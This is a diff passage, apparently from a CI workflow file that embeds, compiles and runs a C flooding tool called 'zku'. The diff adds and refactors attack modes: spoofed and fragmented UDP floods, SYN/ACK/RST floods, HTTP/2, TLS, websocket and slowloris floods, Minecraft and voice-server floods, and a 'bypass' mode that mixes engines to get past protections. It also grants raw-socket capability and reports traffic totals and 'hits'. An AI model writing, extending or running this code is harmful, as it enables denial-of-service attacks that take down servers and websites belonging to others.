+                                   !strcmp(mode, "mcbe") || !strcmp(mode, "voice")) ? SOCK_DGRAM : SOCK_STREAM;
               char ps[16]; snprintf(ps, sizeof ps, "%d", port);
               if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) {
                   fprintf(stderr, "resolve failed: %s\n", host); return 1;
@@ -1073,6 +1523,7 @@ jobs:
 
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN);
               if (ncpu < 1) ncpu = 1;
+              g_ncpu = ncpu;
 
           #ifndef NO_TLS
               g_ctx = SSL_CTX_new(TLS_client_method());
@@ -1080,50 +1531,103 @@ jobs:
                   SSL_CTX_set_verify(g_ctx, SSL_VERIFY_NONE, NULL);
                   SSL_CTX_set_session_cache_mode(g_ctx,
                       SSL_SESS_CACHE_CLIENT | SSL_SESS_CACHE_NO_INTERNAL_STORE);
-                  SSL_CTX_set_mode(g_ctx, SSL_MODE_RELEASE_BUFFERS);
-                  SSL_CTX_set_options(g_ctx, SSL_OP_LEGACY_SERVER_CONNECT);
-                  static const unsigned char alpn_h11[] = { 8, 'h','t','t','p','/','1','.','1' };
-                  SSL_CTX_set_alpn_protos(g_ctx, alpn_h11, sizeof(alpn_h11));
+                  SSL_CTX_set_mode(g_ctx, SSL_MODE_RELEASE_BUFFERS | SSL_MODE_ENABLE_PARTIAL_WRITE |
+                                         SSL_MODE_ACCEPT_MOVING_WRITE_BUFFER);
+                  SSL_CTX_set_options(g_ctx, SSL_OP_LEGACY_SERVER_CONNECT | SSL_OP_IGNORE_UNEXPECTED_EOF);
+                  SSL_CTX_set_ciphersuites(g_ctx,
+                      "TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256");
+                  SSL_CTX_set1_curves_list(g_ctx, "X25519:P-256:P-384");
+                  static const unsigned char alpn[] = { 2,'h','2', 8,'h','t','t','p','/','1','.','1' };
+                  SSL_CTX_set_alpn_protos(g_ctx, alpn, sizeof(alpn));
+          #ifdef SSL_OP_ENABLE_KTLS
+                  SSL_CTX_set_options(g_ctx, SSL_OP_ENABLE_KTLS);
+          #endif
+                  SSL_CTX_set_security_level(g_ctx, 1);
+          #if OPENSSL_VERSION_NUMBER >= 0x30200000L
+                  SSL_CTX_set_grease_enabled(g_ctx, 1);
+                  SSL_CTX_set_permute_extensions(g_ctx, 1);
+          #endif
               }
           #endif
+
+              pthread_t th[256];
+              int k = 0;
 
               if (!strcmp(mode, "udp")) {
                   int pkt = (argc > 5) ? atoi(argv[5]) : 1400;
                   if (pkt < 1) pkt = 1;
                   if (pkt > 65507) pkt = 65507;
                   uarg_t a = { .pkt = pkt, .dst = dst };
-                  pthread_t th[256]; int nt = ncpu > 256 ? 256 : ncpu;
-                  for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, udp_thread, &a);
-                  printf("[zku] udp %s:%d pkt=%d thr=%d dur=%ld\n", host, port, pkt, nt, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
+                  spawn_many(udp_thread, &a, ncpu > 200 ? 200 : ncpu, th, &k);
+                  printf("[zku] udp %s:%d pkt=%d thr=%d dur=%ld\n", host, port, pkt, k, dur);
+              }
+              else if (!strcmp(mode, "udpf")) {
+                  int pkt = (argc > 5) ? atoi(argv[5]) : 1200;
+                  sarg_t a = { .dst = dst, .pkt = pkt, .pl = PL_RAW };
+                  spawn_many(frag_udp_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
+                  printf("[zku] udpf %s:%d frag=2 thr=%d dur=%ld\n", host, port, k, dur);
+              }
+              else if (!strcmp(mode, "syn") || !strcmp(mode, "ack") || !strcmp(mode, "rst")) {
+                  targ_t a = { .dst = dst,
+                               .flags = !strcmp(mode, "syn") ? 1 : (!strcmp(mode, "ack") ? 2 : 3) };
+                  spawn_many(tcpflag_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
+                  printf("[zku] %s %s:%d thr=%d dur=%ld\n", mode, host, port, k, dur);
+              }
+              else if (!strcmp(mode, "tcp")) {
+                  targ_t a = { .dst = dst, .flags = 1 };
+                  spawn_many(tcp_thread, &a, ncpu > 200 ? 200 : ncpu, th, &k);
+                  printf("[zku] tcp %s:%d thr=%d dur=%ld\n", host, port, k, dur);
+              }
+              else if (!strcmp(mode, "h2") || !strcmp(mode, "h2p") || !strcmp(mode, "h2c") ||
+                       !strcmp(mode, "tls") || !strcmp(mode, "ws") || !strcmp(mode, "slow")) {
+                  h2arg_t a = { .dst = dst, .host = g_vhost, .port = port,
+                                .tls = !strcmp(mode, "h2c") ? 0 : 1,
+                                .post = !strcmp(mode, "h2p") };
+                  int n = ncpu * 2;
+                  if (n < 24) n = 24;
+                  if (n > 160) n = 160;
+                  void *(*fn)(void*) = h2_thread;
+                  if (!strcmp(mode, "tls")) fn = tls_thread;
+                  else if (!strcmp(mode, "ws")) fn = ws_thread;
+                  else if (!strcmp(mode, "slow")) fn = slow_thread;
+                  spawn_many(fn, &a, n, th, &k);
+                  printf("[zku] %s %s:%d host=%s thr=%d dur=%ld\n", mode, host, port, g_vhost, k, dur);
               }
               else if (!strcmp(mode, "bypass")) {
-                  int nt = ncpu * 8; if (nt < 24) nt = 24; if (nt > 128) nt = 128;
                   int udponly = (port == 19132 || port == 19133);
-                  barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
-                  targ_t ta = { .dst = dst };
-                  pthread_t th[256];
-                  int k = 0;
-                  for (int i = 0; i < nt; i++) {
-                      args[i].dst = dst;
-                      args[i].host = host;
-                      args[i].port = port;
-                      args[i].strat = udponly ? (i & 1 ? BP_RAKNET : BP_QUERY) : pick_strat(i, port);
-                      if (args[i].strat == BP_RAKNET || args[i].strat == BP_QUERY)
-                          pthread_create(&th[k++], NULL, bypass_udp_thread, &args[i]);
-                      else
-                          pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
+                  int web = !udponly && port != 25565;
+                  h2arg_t h2a = { .dst = dst, .host = g_vhost, .port = port, .tls = 1, .post = 0 };
+                  h2arg_t h2ca = { .dst = dst, .host = g_vhost, .port = port, .tls = 0, .post = 0 };
+                  barg_t ra = { .dst = dst, .host = g_vhost, .port = port, .strat = BP_RAKNET };
+                  barg_t qa = { .dst = dst, .host = g_vhost, .port = port, .strat = BP_QUERY };
+                  targ_t ta = { .dst = dst, .flags = 1 };
+                  marg_t ma = { .dst = dst, .host = g_vhost, .port = port };
+
+                  if (udponly) {
+                      spawn_many(bypass_udp_thread, &ra, 48, th, &k);
+                      spawn_many(bypass_udp_thread, &qa, 32, th, &k);
+                      spawn_many(tcpflag_thread, &ta, 8, th, &k);
+                  } else if (port == 25565) {
+                      spawn_many(mc_thread, &ma, 48, th, &k);
+                      spawn_many(tcpflag_thread, &ta, 8, th, &k);
+                  } else {
+                      int base = ncpu * 2;
+                      if (base < 24) base = 24;
+                      if (base > 96) base = 96;
+                      if (port == 443 || port == 8443) {
+                          spawn_many(h2_thread, &h2a, base, th, &k);
+                          spawn_many(tls_thread, &h2a, base / 4, th, &k);
+                          spawn_many(ws_thread, &h2a, base / 4, th, &k);
+                          spawn_many(slow_thread, &h2a, base / 6, th, &k);
+                      } else {
+                          spawn_many(h2_thread, &h2ca, base, th, &k);
+                          spawn_many(h2_thread, &h2a, base / 2, th, &k);
+                          spawn_many(slow_thread, &h2ca, base / 4, th, &k);
+                      }
+                      spawn_many(tcpflag_thread, &ta, 12, th, &k);
+                      (void)web;
                   }
-                  int ns = nt / 4;
-                  if (ns < 2) ns = 2;
-                  for (int i = 0; i < ns && k < 256; i++) pthread_create(&th[k++], NULL, syn_thread, &ta);
-                  printf("[zku] bypass %s:%d flows=%d thr=%d dur=%ld\n", host, port, BSLOT * nt, k, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
-                  free(args);
+                  printf("[zku] bypass %s:%d host=%s engines=%d dur=%ld\n", host, port, g_vhost, k, dur);
               }
               else if (!strcmp(mode, "mcbe") || !strcmp(mode, "voice")) {
                   int rak = !strcmp(mode, "mcbe");
@@ -1131,42 +1635,13 @@ jobs:
                   if (pkt < 8) pkt = 8;
                   if (pkt > PAY_MAX) pkt = PAY_MAX;
                   sarg_t a = { .dst = dst, .pkt = pkt, .pl = rak ? PL_RAKNET : PL_RAW };
-                  int nt = ncpu * 2; if (nt > 256) nt = 256;
-                  pthread_t th[256];
-                  for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, spoof_udp_thread, &a);
-                  printf("[zku] %s %s:%d pkt=%d thr=%d dur=%ld\n", mode, host, port, pkt, nt, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
-              }
-              else if (!strcmp(mode, "syn")) {
-                  targ_t a = { .dst = dst };
-                  int nt = ncpu * 2; if (nt > 256) nt = 256;
-                  pthread_t th[256];
-                  for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, syn_thread, &a);
-                  printf("[zku] syn %s:%d thr=%d dur=%ld\n", host, port, nt, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
+                  spawn_many(spoof_udp_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
+                  printf("[zku] %s %s:%d pkt=%d thr=%d dur=%ld\n", mode, host, port, pkt, k, dur);
               }
               else if (!strcmp(mode, "mcjava")) {
-                  marg_t a = { .dst = dst, .host = host, .port = port };
-                  int nt = ncpu * 2; if (nt > 256) nt = 256;
-                  pthread_t th[256];
-                  for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, mc_thread, &a);
-                  printf("[zku] mcjava %s:%d thr=%d dur=%ld\n", host, port, nt, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
-              }
-              else if (!strcmp(mode, "tcp")) {
-                  targ_t a = { .dst = dst };
-                  pthread_t th[256]; int nt = ncpu > 256 ? 256 : ncpu;
-                  for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, tcp_thread, &a);
-                  printf("[zku] tcp %s:%d thr=%d dur=%ld\n", host, port, nt, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
+                  marg_t a = { .dst = dst, .host = g_vhost, .port = port };
+                  spawn_many(mc_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
+                  printf("[zku] mcjava %s:%d thr=%d dur=%ld\n", host, port, k, dur);
               }
               else {
                   int conns = (argc > 5) ? atoi(argv[5]) : 256;
@@ -1181,22 +1656,20 @@ jobs:
                   g_tls = 0;
           #endif
                   int nt = ncpu < 8 ? ncpu : 8; if (nt > conns) nt = conns;
-                  hctx_t *ctxs = calloc((size_t)nt, sizeof(hctx_t));
-                  pthread_t th[8];
+                  hctx_t *ctxs = (hctx_t*)calloc((size_t)nt, sizeof(hctx_t));
                   for (int i = 0; i < nt; i++) {
-                      ctxs[i].dst = dst; ctxs[i].host = host; ctxs[i].pipe = pipe;
+                      ctxs[i].dst = dst; ctxs[i].host = g_vhost; ctxs[i].pipe = pipe;
                       ctxs[i].nconn = conns / nt + (i < conns % nt ? 1 : 0);
-                      pthread_create(&th[i], NULL, http_thread, &ctxs[i]);
+                      pthread_create(&th[k++], NULL, http_thread, &ctxs[i]);
                   }
-                  printf("[zku] %s %s:%d conns=%d pipe=%d thr=%d tls=%d dur=%ld\n",
-                         mode, host, port, conns, pipe, nt, g_tls, dur);
-                  for (long s = 0; s < dur && g_run; s++) sleep(1);
-                  g_run = 0;
-                  for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
-                  free(ctxs);
+                  printf("[zku] %s %s:%d host=%s conns=%d pipe=%d thr=%d tls=%d dur=%ld\n",
+                         mode, host, port, g_vhost, conns, pipe, nt, g_tls, dur);
               }
 
+              for (long s = 0; s < dur && g_run; s++) sleep(1);
               g_run = 0;
+              for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
+
               pthread_join(stid, NULL);
               if (g_rate) pthread_join(rtid, NULL);
               printf("\nTOTAL: %.2f GB, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
@@ -1208,7 +1681,7 @@ jobs:
           zkuEOF
 
           if ! gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>/dev/null; then
-            if [ "$MODE" = "https" ]; then echo "FATAL: no tls" >&2; exit 1; fi
+            if [ "${MODE}" = "https" ]; then echo "FATAL: no tls" >&2; exit 1; fi
             gcc -O3 -march=native -DNO_TLS -pthread -o zku zku.c
           fi
 
@@ -1227,6 +1700,8 @@ jobs:
 
           if sudo setcap cap_net_raw+ep ./zku 2>/dev/null; then SUDO=""; else SUDO="sudo"; fi
           export ZKU_RATE="${RATE:-450}"
+          export ZKU_HOST="${VHOST:-}"
+          export ZKU_PATH="${PATHX:-}"
 
           if [ "${SYNC:-0}" = "1" ]; then
             DEADLINE=$(( $(date +%s) + ${SYNC_MIN} * 60 ))
@@ -1289,12 +1764,21 @@ jobs:
 
           case "$MODE" in
             udp)    A="udp $HOST $PORT $DUR $SIZE" ;;
+            udpf)   A="udpf $HOST $PORT $DUR $SIZE" ;;
             bypass) A="bypass $HOST $PORT $DUR" ;;
             mcbe)   A="mcbe $HOST $PORT $DUR $SIZE" ;;
             voice)  A="voice $HOST $PORT $DUR $SIZE" ;;
             syn)    A="syn $HOST $PORT $DUR" ;;
+            ack)    A="ack $HOST $PORT $DUR" ;;
+            rst)    A="rst $HOST $PORT $DUR" ;;
             mcjava) A="mcjava $HOST $PORT $DUR" ;;
             tcp)    A="tcp $HOST $PORT $DUR" ;;
+            h2)     A="h2 $HOST $PORT $DUR" ;;
+            h2p)    A="h2p $HOST $PORT $DUR" ;;
+            h2c)    A="h2c $HOST $PORT $DUR" ;;
+            ws)     A="ws $HOST $PORT $DUR" ;;
+            slow)   A="slow $HOST $PORT $DUR" ;;
+            tls)    A="tls $HOST $PORT $DUR" ;;
             http)   A="http $HOST $PORT $DUR $CONNS $PIPE" ;;
             https)  A="https $HOST $PORT $DUR $CONNS $PIPE" ;;
             *) echo "bad mode: $MODE" >&2; exit 1 ;;
